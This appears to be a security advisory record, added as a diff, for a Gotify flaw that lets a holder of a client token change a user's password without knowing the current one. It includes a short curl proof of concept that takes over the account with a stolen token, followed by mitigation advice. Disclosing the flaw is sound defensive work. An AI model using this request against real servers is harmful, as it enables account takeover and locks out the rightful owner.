@@ -1,0 +1,79 @@
+advisory_id: GHSA-3hcj-9m7p-wwm9
+datasource_id: github_osv/GHSA-3hcj-9m7p-wwm9
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-3hcj-9m7p-wwm9/GHSA-3hcj-9m7p-wwm9.json
+aliases:
+  - CVE-2026-102603
+summary: |
+  Gotify: Insufficiently Protected Password Change endpoint
+  The password change endpoint (`POST /current/user/password`) in Gotify versions <= 2.9.1 does not require knowledge of the current password. An attacker in possession of a valid client token can set a new password for the affected user. Recovering the account requires administrator intervention or direct database access.
+
+  ## PoC
+
+  ```bash
+  # Attacker has obtained a client token
+  # No prior password knowledge required
+  STOLEN_TOKEN="Cxxxxxxxxxx"
+
+  curl -X POST "http://gotify-host/current/user/password?token=${STOLEN_TOKEN}" \
+    -H "Content-Type: application/json" \
+    -d '{"pass":"attacker_controls_this"}'
+  # Expected response:
+  # HTTP/1.1 200 OK
+  ```
+
+  ## Mitigation
+
+  - Upgrade to Gotify 3.0.0, which introduces step-up authentication: changing the  password now requires re-authenticating with the account password, or
+  - Restrict access to the state-changing endpoints under `/user` and  `/current/user` to trusted networks.
+impacted_packages:
+  - purl: pkg:github/gotify/server
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/gotify/server
+        commit: a8744482c668e07a61798573ec8e17bd3f6009f9
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.3'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-3hcj-9m7p-wwm9/GHSA-3hcj-9m7p-wwm9.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-620
+references:
+  - url: https://github.com/gotify/server
+    reference_type:
+    reference_id:
+  - url: https://github.com/gotify/server/pull/952
+    reference_type: other
+    reference_id: 952
+  - url: https://github.com/gotify/server/commit/a8744482c668e07a61798573ec8e17bd3f6009f9
+    reference_type: other
+    reference_id: a8744482c668e07a61798573ec8e17bd3f6009f9
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-102603
+    reference_type:
+    reference_id: CVE-2026-102603
+  - url: https://github.com/gotify/server/security/advisories/GHSA-3hcj-9m7p-wwm9
+    reference_type: other
+    reference_id: GHSA-3hcj-9m7p-wwm9
+  - url: https://github.com/gotify/server/releases/tag/v3.0.0
+    reference_type: other
+    reference_id: v3.0.0
+exploits: []
+status: Published
+date_published: '2026-10-15 20:15:38+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.8'
+  risk_score: '2.4'
